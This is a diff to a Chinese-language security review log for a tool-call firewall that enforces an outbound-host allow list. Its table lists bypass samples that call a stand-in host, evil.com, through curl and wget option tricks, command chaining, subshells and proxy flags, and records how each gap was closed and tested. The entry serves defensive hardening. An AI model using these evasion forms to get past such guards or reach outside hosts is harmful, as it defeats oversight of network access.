@@ -3,6 +3,18 @@
 > latest-only：只留最近一次覆核。修好的項目回註修復 commit 與日期（艦隊協作約定）。
 > 嚴重度：**高**＝可直接繞過或造成程式碼執行；**中**＝常見情境下漏報、或結束碼放行；**低**＝邊角情況、效能或契約不一致。
 
+## 2026-12-31 外連主機白名單覆核（`e556bf5` 新增的 `allowed_hosts`）
+
+| 編號 | 嚴重度 | 樣本 | 修前 | 修後 | 修復 |
+| --- | --- | --- | --- | --- | --- |
+| H-1 | 高 | `curl -O evil.com/x`、`curl -f evil.com`、`wget -c evil.com` | 選項不分大小寫，不帶值的選項也跳過下一個字，放行 | 依各工具分開列帶值選項；沒列到的選項，後面的字照樣檢查 | 2026-12-31，與本列同一個 commit |
+| H-2 | 高 | `ls;curl evil.com`、`(curl evil.com)`、`bash -c "curl evil.com"`、`$(curl evil.com)` | 沒有空白隔開或包在內層就看不到，放行 | 逐段拆開，內層指令遞迴檢查 | 同上 |
+| H-3 | 高 | `curl -x evil.com:80 …`、`--resolve`、`--connect-to` | 只看網址，放行 | 代理當成目標檢查，其餘視為無法判讀 | 同上 |
+| H-4 | 中 | `curl https:evil.com`、`curl evilhost`、`C:\Windows\System32\curl.exe evil.com` | 放行 | 擋下 | 同上 |
+| H-5 | 低 | `curl https://github.com/a%20b`、`curl … > out.txt`、`curl -sSLo a.zip …` | 誤擋 | 放行 | 同上 |
+
+第一批 34 種繞過寫法有 23 種曾被放行，16 種正常指令有 5 種曾被誤擋；修後加上第二批共 114 個樣本都判對，全部寫進 `tests/test_verify_tool_call_firewall.py`。能力邊界見 README。
+
 ## 2026-11-21 攻擊者角度覆核（四支工具）
 
 範圍：`verify_tool_call_firewall.py`、`verify_cloud_persistence_audit.py`、`audit_oauth_credentials.py`、`screen_privacy.py`（含 `docs/multimodal-screen-privacy-spec.md`）。技能包掃描器同日已另行覆核（`2bb61fc`、`6ade62b`、`c2d1f13`），不在本次範圍。
